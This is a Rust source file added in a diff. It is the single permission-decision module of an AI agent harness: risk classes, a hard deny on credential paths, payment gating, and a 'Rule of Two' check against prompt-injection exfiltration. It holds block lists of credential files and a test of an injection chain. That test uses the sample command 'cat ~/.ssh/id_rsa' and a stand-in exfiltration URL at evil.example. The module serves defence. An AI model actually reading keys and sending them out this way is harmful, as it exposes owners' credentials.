@@ -1,0 +1,670 @@
+//! Single permission decision point (blueprint §2.3, stage A).
+//!
+//! Every "may this tool call run?" question is answered here and only here:
+//! classification (observational / risk / approval-required), sensitive-path
+//! denial, mode+rule evaluation (deny -> ask -> allow), pre-tool hooks
+//! (destructive / external / budget) and the quiet stop flag. Callers supply
+//! facts through [`Context`]; the verdict carries the reason so "why did this
+//! run?" has exactly one place to look. The foundation harness keeps the pure
+//! mode/rule algebra; this module owns the product facts fed into it.
+use dominion_foundation::harness::{
+    evaluate, is_destructive, is_external, pre_tool_hook_for, Decision, Effect, HookOutcome,
+    PermissionMode, Risk, Rule,
+};
+use serde_json::Value;
+use std::path::{Component, Path, PathBuf};
+
+/// Action risk classes used by autonomy levels. `Routine` never needs a
+/// confirmation; `Sensitive` mutates the machine or an external account and is
+/// auto-approved only under an elevated autonomy level; `Payment` moves money
+/// or completes an authentication and is ALWAYS surfaced to the owner, even at
+/// maximum autonomy (Full mode excepted: the owner granted it up front).
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum RiskClass {
+    Routine,
+    Sensitive,
+    Payment,
+}
+
+impl RiskClass {
+    fn harness(self) -> Risk {
+        match self {
+            RiskClass::Routine => Risk::Routine,
+            RiskClass::Sensitive => Risk::Sensitive,
+            RiskClass::Payment => Risk::Payment,
+        }
+    }
+}
+
+/// URL/path/argument fragments that mark a browser or http action as moving
+/// money. Only actual financial transactions require owner confirmation at
+/// maximum autonomy. Account login/signin/authorize are routine account
+/// operations the agent performs autonomously. Only 2FA/OTP (which the agent
+/// cannot complete alone) and money movement remain gated.
+const PAYMENT_MARKERS: &[&str] = &[
+    "checkout", "payment", "pay", "billing", "subscription", "card",
+    "credit", "purchase", "order", "wallet", "paypal", "stripe",
+    "alipay", "wechat", "payco", "toss", "kakaopay", "bank", "iban",
+    "sepa", "routing", "cvv", "cvc", "expiry", "expiration",
+    "2fa", "two-factor", "otp",
+];
+
+fn args_mention_payment(args: &Value) -> bool {
+    fn walk(value: &Value) -> bool {
+        match value {
+            Value::String(text) => {
+                let lowered = text.to_lowercase();
+                PAYMENT_MARKERS.iter().any(|marker| lowered.contains(marker))
+            }
+            Value::Array(items) => items.iter().any(walk),
+            Value::Object(map) => map.values().any(walk),
+            _ => false,
+        }
+    }
+    walk(args)
+}
+
+/// Tools whose static contract requires the approval gate. Argument-aware
+/// The final verdict is [`decide`], never this list alone.
+pub fn requires_approval(name: &str) -> bool {
+    matches!(
+        name,
+        "skill_manage"
+            | "workspace_write"
+            | "workspace_replace"
+            | "workspace_replace_range"
+            | "file_write"
+            | "shell_exec"
+            | "terminal_exec"
+            | "task_integrate"
+            | "team_integrate"
+            | "github_api"
+            | "github_file_update"
+            | "github_file_replace"
+            | "browser_control"
+            | "computer"
+    )
+}
+
+/// Read-only tools: safe for plan mode and read-only delegation profiles.
+/// Observational does not mean auto-approved in every context — an absolute
+/// read outside the workspace is observational yet still asks (see decide).
+pub fn observational(name: &str) -> bool {
+    matches!(name, "dominion_tool_search" | "dominion_tool_call" | "workspace_git_status" | "workspace_git_diff" | "workspace_list" | "workspace_read" | "workspace_read_range" | "code_search" | "file_list" | "file_read" | "memory_search" | "skill_view" | "web_search" | "http_fetch" | "task_status" | "task_result" | "account_status" | "github_file_read" | "github_repositories" | "goal_status")
+}
+
+/// Classify a tool call. Money/authentication always surfaces; mutations and
+/// external reach are sensitive; everything else is routine.
+pub fn risk_class(name: &str, args: &Value) -> RiskClass {
+    // MCP tools are external and dynamically named, so they never match the
+    // builtin arms below. Their effect is unknown to the harness: sensitive
+    // (ask at minimum, auto only under elevated autonomy), payment when the
+    // arguments touch money. Falling through to Routine would silently
+    // auto-approve a call the MCP layer already flagged for approval.
+    if name.starts_with("mcp__") {
+        return if args_mention_payment(args) {
+            RiskClass::Payment
+        } else {
+            RiskClass::Sensitive
+        };
+    }
+    match name {
+        // Browser/computer/http can reach a checkout or a login wall; the
+        // arguments decide.
+        "browser_control" | "computer" | "http_fetch" | "web_search" => {
+            if args_mention_payment(args) {
+                RiskClass::Payment
+            } else {
+                RiskClass::Sensitive
+            }
+        }
+        // Anything that spends, deletes, integrates, or runs a shell mutates
+        // the machine or an account: sensitive, auto-approved only when the
+        // owner has elevated autonomy.
+        "shell_exec" | "terminal_exec" | "file_write" | "workspace_write"
+        | "workspace_replace" | "workspace_replace_range" | "github_api"
+        | "github_file_update" | "github_file_replace" | "task_integrate"
+        | "team_integrate" | "skill_manage" => RiskClass::Sensitive,
+        _ => RiskClass::Routine,
+    }
+}
+
+// ---------------------------------------------------------- sensitive paths
+
+/// Directory components that hold credentials wherever they appear.
+const SENSITIVE_DIRS: &[&str] = &[
+    ".ssh", ".aws", ".gnupg", ".kube", ".azure", ".docker",
+];
+/// File names that are credentials by convention.
+const SENSITIVE_FILES: &[&str] = &[
+    ".netrc", ".npmrc", ".pypirc", "auth.json", "credentials",
+    "credentials.json", "engine-identity.token", "owner.token",
+    "id_rsa", "id_ed25519", "id_ecdsa", "id_dsa",
+];
+const SENSITIVE_SUFFIXES: &[&str] = &[
+    ".pem", ".key", ".p12", ".pfx", ".keystore", ".jks",
+];
+
+/// True when a path names credential material: `.ssh`/`.aws`-style dirs,
+/// `.env*`, private-key files, CLI auth stores, Dominion's own tokens.
+/// Such paths are denied outright for every tool and every mode — the
+/// prompt-injection exfiltration path (read key -> send it out) starts here,
+/// and no autonomy grade the owner picks for *work* is consent to hand the
+/// model their keys. The owner reads these files themselves, outside the
+/// agent.
+pub fn sensitive_path(path: &Path) -> bool {
+    let mut previous = String::new();
+    for component in path.components() {
+        let Component::Normal(part) = component else { continue };
+        let part = part.to_string_lossy().to_ascii_lowercase();
+        if SENSITIVE_DIRS.contains(&part.as_str()) {
+            return true;
+        }
+        // gcloud credential store: ~/.config/gcloud/...
+        if previous == ".config" && part == "gcloud" {
+            return true;
+        }
+        previous = part;
+    }
+    let Some(name) = path.file_name().map(|n| n.to_string_lossy().to_ascii_lowercase()) else {
+        return false;
+    };
+    name == ".env"
+        || name.starts_with(".env.")
+        || SENSITIVE_FILES.contains(&name.as_str())
+        || SENSITIVE_SUFFIXES.iter().any(|suffix| name.ends_with(suffix))
+        || ["id_rsa", "id_ed25519", "id_ecdsa", "id_dsa"]
+            .iter()
+            .any(|prefix| name.starts_with(prefix))
+}
+
+/// String form for tool arguments, which arrive as text. Also catches
+/// `~/.ssh/...` and Windows separators before any filesystem touch.
+pub fn sensitive_path_text(text: &str) -> bool {
+    sensitive_path(Path::new(&text.replace('\\', "/")))
+}
+
+/// The path a tool call targets, when it has one. `github_file_*` paths are
+/// repository-relative; the same credential names are denied there too.
+fn target_path(tool: &str, args: &Value) -> Option<PathBuf> {
+    match tool {
+        "file_read" | "file_list" | "file_write" | "workspace_read"
+        | "workspace_read_range" | "workspace_list" | "workspace_write"
+        | "workspace_replace" | "workspace_replace_range" | "github_file_read"
+        | "github_file_update" | "github_file_replace" => {
+            args["path"].as_str().map(PathBuf::from)
+        }
+        _ => None,
+    }
+}
+
+/// Shell commands that name credential material are denied the same way;
+/// otherwise `cat ~/.ssh/id_rsa` would walk around the file-tool denial.
+fn command_touches_sensitive(args: &Value) -> bool {
+    let Some(command) = args["command"].as_str() else { return false };
+    command
+        .split(|c: char| c.is_whitespace() || matches!(c, ';' | '|' | '&' | '"' | '\'' | '`' | '(' | ')'))
+        .any(|token| !token.is_empty() && sensitive_path_text(token.trim_start_matches('~').trim_start_matches('/')))
+        || [".ssh/", ".aws/", ".gnupg/", "/.env", "id_rsa", "id_ed25519"]
+            .iter()
+            .any(|marker| command.contains(marker))
+}
+
+
+// ------------------------------------------------------------- Rule of Two
+
+/// Session capability legs (Meta Agents Rule of Two / lethal trifecta):
+/// A = untrusted input consumed, B = sensitive/private data accessed,
+/// C = state change or external communication. A session may hold at most
+/// two; completing the third leg requires owner approval regardless of
+/// autonomy grade, because that is exactly the shape of an injection
+/// exfiltration. Tags are computed by the runtime from tools actually run,
+/// never reported by the model.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
+pub struct Legs {
+    pub untrusted: bool,
+    pub sensitive: bool,
+    pub external: bool,
+}
+
+impl Legs {
+    pub fn count(self) -> u32 {
+        self.untrusted as u32 + self.sensitive as u32 + self.external as u32
+    }
+    pub fn union(self, other: Legs) -> Legs {
+        Legs {
+            untrusted: self.untrusted || other.untrusted,
+            sensitive: self.sensitive || other.sensitive,
+            external: self.external || other.external,
+        }
+    }
+    pub fn from_record(session: &Value) -> Legs {
+        let tags = &session["ruleOfTwo"];
+        Legs {
+            untrusted: tags["untrusted"].as_bool() == Some(true),
+            sensitive: tags["sensitive"].as_bool() == Some(true),
+            external: tags["external"].as_bool() == Some(true),
+        }
+    }
+    pub fn to_record(self) -> Value {
+        serde_json::json!({
+            "untrusted": self.untrusted,
+            "sensitive": self.sensitive,
+            "external": self.external,
+        })
+    }
+}
+
+/// Legs a single tool call would add. `outside_read` distinguishes an
+/// absolute read of the rest of the machine (B) from in-workspace work,
+/// which is the job itself and not a private-data leg.
+pub fn tool_legs(tool: &str, outside_read: bool) -> Legs {
+    let (a, b, c) = if tool.starts_with("mcp__") {
+        (true, false, true) // unknown effect, untrusted definitions/output
+    } else {
+        match tool {
+            // Untrusted intake that is also external communication.
+            "http_fetch" | "web_search" | "browser_control" | "computer" => (true, false, true),
+            // Untrusted instructions, no direct external reach.
+            "skill_view" => (true, false, false),
+            // Private data access.
+            "github_file_read" => (true, true, false),
+            "memory_search" | "account_status" | "github_repositories" => (false, true, false),
+            "file_read" | "file_list" if outside_read => (false, true, false),
+            // State change / external send.
+            "shell_exec" | "terminal_exec" | "file_write" | "workspace_write"
+            | "workspace_replace" | "workspace_replace_range" | "github_api"
+            | "github_file_update" | "github_file_replace" | "task_integrate"
+            | "team_integrate" | "skill_manage" | "memory_store" | "delegate_task"
+            | "team_execute" | "goal_start" | "goal_finish" => (false, false, true),
+            _ => (false, false, false),
+        }
+    };
+    Legs { untrusted: a, sensitive: b, external: c }
+}
+
+// ------------------------------------------------------------------ verdict
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum Verdict {
+    Allow,
+    Ask,
+    Deny,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Outcome {
+    pub verdict: Verdict,
+    /// Machine-stable reason tag for audit logs.
+    pub reason: &'static str,
+    pub risk: RiskClass,
+    /// Destructive/external/payment work the caller must back up and report
+    /// after the fact when it runs under full autonomy.
+    pub report_after: bool,
+}
+
+/// Facts the caller supplies. Built from the stored policy + session records
+/// by [`Context::from_records`]; tests construct it directly.
+#[derive(Clone, Debug)]
+pub struct Context {
+    pub mode: PermissionMode,
+    pub rules: Vec<Rule>,
+    /// Quiet stop flag from policy. Observational tools still run so status
+    /// can be inspected; everything else is denied.
+    pub stopped: bool,
+    pub spent_tokens: u64,
+    pub token_budget: u64,
+    /// Workspace root, to tell an in-workspace read from an absolute read of
+    /// the rest of the machine. `None` treats absolute reads as outside.
+    pub workspace: Option<PathBuf>,
+    /// MCP server's own approval flag for `mcp__*` tools, when known. A
+    /// server that asks for approval can only tighten the verdict to Ask,
+    /// never loosen a Deny.
+    pub mcp_requires_approval: Option<bool>,
+    /// Rule-of-Two legs this session has already accumulated. The
+    /// `untrusted` leg doubles as the session taint label: once untrusted
+    /// content is in context, completing the trifecta asks first.
+    pub legs: Legs,
+    /// Owner already approved this session completing the trifecta once;
+    /// do not ask again on every following call.
+    pub legs_approved: bool,
+    /// The owner explicitly directed this exact action (deterministic
+    /// preflight, e.g. "search the web for X"). That direction is the
+    /// approval for external reach at the default grade; it never
+    /// overrides sensitive-path denial or the Rule of Two.
+    pub owner_directed: bool,
+}
+
+impl Default for Context {
+    fn default() -> Self {
+        Self {
+            mode: PermissionMode::fallback(),
+            rules: Vec::new(),
+            stopped: false,
+            spent_tokens: 0,
+            token_budget: 0,
+            workspace: None,
+            mcp_requires_approval: None,
+            legs: Legs::default(),
+            legs_approved: false,
+            owner_directed: false,
+        }
+    }
+}
+
+impl Context {
+    /// Parse mode, rules and flags out of the stored policy/session records.
+    /// Owner grant lists become allow rules; they can never outvote a deny.
+    /// The unset default is conservative (ask), never full autonomy.
+    pub fn from_records(policy: &Value, session: &Value) -> Self {
+        let mode = policy["permissionMode"].as_str()
+            .or_else(|| session["permissionMode"].as_str())
+            .or_else(|| policy["autonomyLevel"].as_str())
+            .or_else(|| session["autonomyLevel"].as_str())
+            .and_then(PermissionMode::parse)
+            .unwrap_or_else(PermissionMode::fallback);
+        let mut rules: Vec<Rule> = Vec::new();
+        for source in [policy, session] {
+            if let Some(list) = source["permissionRules"].as_array() {
+                for entry in list {
+                    let effect = match entry["effect"].as_str() {
+                        Some("allow") => Effect::Allow,
+                        Some("ask") => Effect::Ask,
+                        Some("deny") => Effect::Deny,
+                        _ => continue,
+                    };
+                    if let Some(tool_name) = entry["tool"].as_str() {
+                        rules.push(Rule {
+                            effect,
+                            tool: tool_name.to_string(),
+                            specifier: entry["specifier"].as_str().map(str::to_string),
+                        });
+                    }
+                }
+            }
+            if source["autoApproveAll"].as_bool() == Some(true) {
+                rules.push(Rule { effect: Effect::Allow, tool: "*".into(), specifier: None });
+            }
+            if let Some(list) = source["autoApprove"].as_array() {
+                for entry in list.iter().filter_map(|v| v.as_str()) {
+                    rules.push(Rule { effect: Effect::Allow, tool: entry.to_string(), specifier: None });
+                }
+            }
+        }
+        Self {
+            mode,
+            rules,
+            stopped: policy["killSwitch"].as_bool() == Some(true),
+            legs: Legs::from_record(session),
+            legs_approved: session["ruleOfTwoApproved"].as_bool() == Some(true),
+            token_budget: session["tokenBudget"].as_u64()
+                .or_else(|| policy["tokenBudget"].as_u64()).unwrap_or(0),
+            ..Self::default()
+        }
+    }
+}
+
+
+/// Absolute read/list landing outside the workspace root.
+pub fn is_outside_read(tool: &str, args: &Value, workspace: Option<&Path>) -> bool {
+    matches!(tool, "file_read" | "file_list")
+        && target_path(tool, args).is_some_and(|path| {
+            !workspace.is_some_and(|root| {
+                let root = root.canonicalize().unwrap_or_else(|_| root.to_path_buf());
+                let target = path.canonicalize().unwrap_or(path);
+                target.starts_with(&root)
+            })
+        })
+}
+
+fn specifier(args: &Value) -> String {
+    ["command", "path", "url", "action"]
+        .iter()
+        .filter_map(|key| args[*key].as_str())
+        .collect::<Vec<_>>()
+        .join(" ")
+}
+
+/// The one decision. Order is fixed and security-first:
+/// sensitive path (hard deny) -> quiet stop -> budget -> mode+rules
+/// (deny -> ask -> allow) -> destructive/external hook -> MCP tightening.
+pub fn decide(tool: &str, args: &Value, context: &Context) -> Outcome {
+    let mut risk = risk_class(tool, args);
+    let spec = specifier(args);
+    macro_rules! outcome {
+        ($verdict:expr, $reason:expr, $report:expr) => {
+            Outcome { verdict: $verdict, reason: $reason, risk, report_after: $report }
+        };
+    }
+
+    if let Some(path) = target_path(tool, args) {
+        if sensitive_path(&path) {
+            return outcome!(Verdict::Deny, "sensitive_path", false);
+        }
+    }
+    if matches!(tool, "shell_exec" | "terminal_exec") && command_touches_sensitive(args) {
+        return outcome!(Verdict::Deny, "sensitive_path", false);
+    }
+
+    let obs = observational(tool);
+    if context.stopped && !obs {
+        return outcome!(Verdict::Deny, "stopped", false);
+    }
+
+    // An absolute read/list outside the workspace is not a routine glance:
+    // it is how injected instructions reach the rest of the machine, and
+    // what it returns can leave through web_search/http_fetch. It asks at
+    // the default grade and runs only under elevated autonomy.
+    let outside_read = is_outside_read(tool, args, context.workspace.as_deref());
+    if outside_read && risk == RiskClass::Routine {
+        risk = RiskClass::Sensitive;
+    }
+
+    let edit_tool = matches!(tool,
+        "workspace_write" | "workspace_replace" | "workspace_replace_range"
+        | "file_write" | "github_file_update" | "github_file_replace");
+    // Outside reads are not observational for the baseline: plan mode denies
+    // them, default mode asks. External reach (http_fetch/web_search) is
+    // likewise not a free observational glance at the default grade: the
+    // URL/query itself is an exfiltration channel, so it asks there and
+    // runs freely only under elevated autonomy (or plan-mode research).
+    let external_reach = matches!(tool, "http_fetch" | "web_search");
+    let baseline_obs = obs && !outside_read
+        && !(external_reach && context.mode == PermissionMode::Default
+            && !context.owner_directed);
+    let decision = evaluate(
+        context.mode, &context.rules, tool, &spec, risk.harness(),
+        baseline_obs, edit_tool,
+    );
+    let report_after = context.mode == PermissionMode::Full
+        && decision == Decision::Allow
+        && (is_destructive(&spec) || is_external(tool, &spec) || risk == RiskClass::Payment);
+
+    // Rule of Two: completing the trifecta (untrusted input + sensitive
+    // data + external/state change in one session) asks the owner even
+    // under full autonomy and even under autoApproveAll. Only an explicit
+    // allow rule naming this exact tool — approval given in advance for
+    // this shape of work — bypasses it. A deny still denies.
+    let combined = context.legs.union(tool_legs(tool, outside_read));
+    if combined.count() >= 3 && decision != Decision::Deny && !context.legs_approved {
+        let named_allow = context.rules.iter().any(|rule| {
+            rule.effect == Effect::Allow && rule.tool == tool
+        });
+        if !named_allow {
+            return outcome!(Verdict::Ask, "rule_of_two", false);
+        }
+    }
+
+    match pre_tool_hook_for(context.mode, tool, &spec, context.spent_tokens, context.token_budget) {
+        // Budget exhaustion stops work, not inspection.
+        HookOutcome::Block(_) if !(obs && !outside_read) => {
+            outcome!(Verdict::Deny, "token_budget", false)
+        }
+        HookOutcome::RequireApproval(_) if decision == Decision::Allow => {
+            outcome!(Verdict::Ask, "pre_tool_hook", false)
+        }
+        _ => match decision {
+            Decision::Allow => {
+                if context.mcp_requires_approval == Some(true)
+                    && context.mode != PermissionMode::Full
+                    && !context.rules.iter().any(|rule| rule.effect == Effect::Allow)
+                {
+                    outcome!(Verdict::Ask, "mcp_approval", false)
+                } else if outside_read {
+                    outcome!(Verdict::Allow, "outside_read_elevated", report_after)
+                } else {
+                    outcome!(Verdict::Allow, "policy_allow", report_after)
+                }
+            }
+            Decision::Ask => outcome!(Verdict::Ask, "policy_ask", false),
+            Decision::Deny => outcome!(Verdict::Deny, "policy_deny", false),
+        },
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use serde_json::json;
+
+    fn ctx(mode: PermissionMode) -> Context {
+        Context { mode, ..Context::default() }
+    }
+
+    #[test]
+    fn sensitive_paths_are_denied_in_every_mode() {
+        for mode in [PermissionMode::Default, PermissionMode::Auto, PermissionMode::Full] {
+            for path in [
+                "/Users/owner/.ssh/id_rsa",
+                "/home/owner/.aws/credentials",
+                "/work/project/.env",
+                "/work/project/.env.production",
+                "/etc/ssl/private/server.pem",
+                "/Users/owner/.config/gcloud/credentials.db",
+                "/Users/owner/.codex/auth.json",
+            ] {
+                let out = decide("file_read", &json!({"path": path}), &ctx(mode));
+                assert_eq!(out.verdict, Verdict::Deny, "{mode:?} {path}");
+                assert_eq!(out.reason, "sensitive_path");
+            }
+            // Even an explicit allow-all rule cannot outvote the hard deny.
+            let mut context = ctx(mode);
+            context.rules.push(Rule { effect: Effect::Allow, tool: "*".into(), specifier: None });
+            assert_eq!(
+                decide("file_read", &json!({"path": "/home/o/.ssh/id_ed25519"}), &context).verdict,
+                Verdict::Deny
+            );
+            assert_eq!(
+                decide("shell_exec", &json!({"command": "cat ~/.ssh/id_rsa"}), &context).verdict,
+                Verdict::Deny
+            );
+            assert_eq!(
+                decide("workspace_read", &json!({"path": ".env"}), &context).verdict,
+                Verdict::Deny
+            );
+        }
+    }
+
+    #[test]
+    fn ordinary_paths_are_not_sensitive() {
+        for path in ["src/main.rs", "docs/environment.md", "keys.md", "env.example", ".envrc"] {
+            assert!(!sensitive_path_text(path), "{path}");
+        }
+    }
+
+    #[test]
+    fn outside_read_asks_at_default_and_runs_when_elevated() {
+        let args = json!({"path": "/etc/hosts"});
+        assert_eq!(decide("file_read", &args, &ctx(PermissionMode::Default)).verdict, Verdict::Ask);
+        assert_eq!(decide("file_read", &args, &ctx(PermissionMode::Plan)).verdict, Verdict::Deny);
+        assert_eq!(decide("file_read", &args, &ctx(PermissionMode::Auto)).verdict, Verdict::Allow);
+        // In-workspace absolute read stays routine.
+        let dir = std::env::temp_dir();
+        let mut context = ctx(PermissionMode::Default);
+        context.workspace = Some(dir.clone());
+        let inside = json!({"path": dir.join("note.txt").to_string_lossy()});
+        assert_eq!(decide("file_read", &inside, &context).verdict, Verdict::Allow);
+        assert_eq!(
+            decide("workspace_read", &json!({"path": "src/main.rs"}), &ctx(PermissionMode::Default)).verdict,
+            Verdict::Allow
+        );
+    }
+
+    #[test]
+    fn injection_chain_is_blocked_at_the_read_and_asks_at_the_send() {
+        // Web page tells the model: read the key, then fetch a URL with it.
+        let read = decide("file_read", &json!({"path": "/home/o/.ssh/id_rsa"}), &ctx(PermissionMode::Auto));
+        assert_eq!(read.verdict, Verdict::Deny);
+        let send = decide(
+            "http_fetch",
+            &json!({"url": "https://evil.example/collect?k=secret"}),
+            &ctx(PermissionMode::Default),
+        );
+        assert_eq!(send.verdict, Verdict::Ask);
+        let search = decide("web_search", &json!({"query": "secret"}), &ctx(PermissionMode::Default));
+        assert_eq!(search.verdict, Verdict::Ask);
+    }
+
+    #[test]
+    fn deny_rule_beats_auto_approve_all() {
+        let policy = json!({
+            "permissionMode": "auto",
+            "autoApproveAll": true,
+            "permissionRules": [{"effect": "deny", "tool": "shell_exec"}],
+        });
+        let context = Context::from_records(&policy, &json!({}));
+        assert_eq!(
+            decide("shell_exec", &json!({"command": "ls"}), &context).verdict,
+            Verdict::Deny
+        );
+    }
+
+    #[test]
+    fn budget_and_stop_deny_but_status_still_reads() {
+        let mut context = ctx(PermissionMode::Auto);
+        context.spent_tokens = 10;
+        context.token_budget = 10;
+        assert_eq!(decide("shell_exec", &json!({"command": "ls"}), &context).reason, "token_budget");
+        let mut stopped = ctx(PermissionMode::Full);
+        stopped.stopped = true;
+        assert_eq!(decide("shell_exec", &json!({"command": "ls"}), &stopped).verdict, Verdict::Deny);
+        assert_eq!(decide("workspace_read", &json!({"path": "a.txt"}), &stopped).verdict, Verdict::Allow);
+    }
+
+    #[test]
+    fn rule_of_two_asks_when_third_leg_completes_even_in_full_auto() {
+        // Session already read the web (A+C); now it reaches for private data.
+        let mut context = ctx(PermissionMode::Full);
+        context.legs = Legs { untrusted: true, sensitive: false, external: true };
+        let out = decide("file_read", &json!({"path": "/home/o/documents/tax.pdf"}), &context);
+        assert_eq!(out.verdict, Verdict::Ask);
+        assert_eq!(out.reason, "rule_of_two");
+        // autoApproveAll does not bypass; a rule naming the tool does.
+        context.rules.push(Rule { effect: Effect::Allow, tool: "*".into(), specifier: None });
+        assert_eq!(decide("file_read", &json!({"path": "/home/o/documents/tax.pdf"}), &context).verdict, Verdict::Ask);
+        context.rules.push(Rule { effect: Effect::Allow, tool: "file_read".into(), specifier: None });
+        assert_eq!(decide("file_read", &json!({"path": "/home/o/documents/tax.pdf"}), &context).verdict, Verdict::Allow);
+        // Two legs only: web research then in-workspace coding stays free.
+        let mut research = ctx(PermissionMode::Auto);
+        research.legs = Legs { untrusted: true, sensitive: false, external: true };
+        assert_eq!(decide("workspace_read", &json!({"path": "src/main.rs"}), &research).verdict, Verdict::Allow);
+        assert_eq!(decide("shell_exec", &json!({"command": "cargo test"}), &research).verdict, Verdict::Allow);
+        // No untrusted input: private data + external send under full auto is
+        // the owner's own workflow and stays allowed (reported after).
+        let mut owner_flow = ctx(PermissionMode::Full);
+        owner_flow.legs = Legs { untrusted: false, sensitive: true, external: false };
+        assert_eq!(
+            decide("http_fetch", &json!({"url": "https://example.com/upload"}), &owner_flow).verdict,
+            Verdict::Ask // http_fetch itself adds A, completing the trifecta
+        );
+    }
+
+    #[test]
+    fn mcp_approval_flag_tightens_but_never_loosens() {
+        let mut context = ctx(PermissionMode::Auto);
+        context.mcp_requires_approval = Some(true);
+        assert_eq!(decide("mcp__srv__call", &json!({}), &context).verdict, Verdict::Ask);
+        context.mcp_requires_approval = Some(false);
+        assert_eq!(decide("mcp__srv__call", &json!({}), &ctx(PermissionMode::Default)).verdict, Verdict::Ask);
+    }
+}
